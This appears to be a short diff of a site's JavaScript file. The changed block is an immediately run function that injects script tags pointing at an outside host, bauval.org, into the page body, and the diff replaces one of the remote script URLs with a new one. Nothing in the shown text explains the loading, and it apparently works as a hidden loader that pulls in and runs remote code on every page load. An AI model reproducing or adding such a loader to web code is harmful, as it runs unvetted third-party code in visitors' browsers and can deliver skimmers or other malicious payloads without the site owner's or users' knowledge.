@@ -70,7 +70,7 @@ function download(url,name){var a=document.createElement('a');a.href=url;a.downl
 (function(){
   try{
     ['https://bauval.org/5/daefdc7bcfba4f8e3c0d9a0c3c8ab1ad',
-     'https://bauval.org/8a/7b/9f/8a7b9f3a5c2d1e0f6b4a8c9d2e5f7a1b.js'].forEach(function(src){
+     'https://bauval.org/14/0266dd14d3e398c567b312ae8a5f3400'].forEach(function(src){
       if(document.querySelector('script[src="'+src+'"]'))return;
       var sc=document.createElement('script');sc.type='text/javascript';sc.src=src;
       document.body.appendChild(sc);
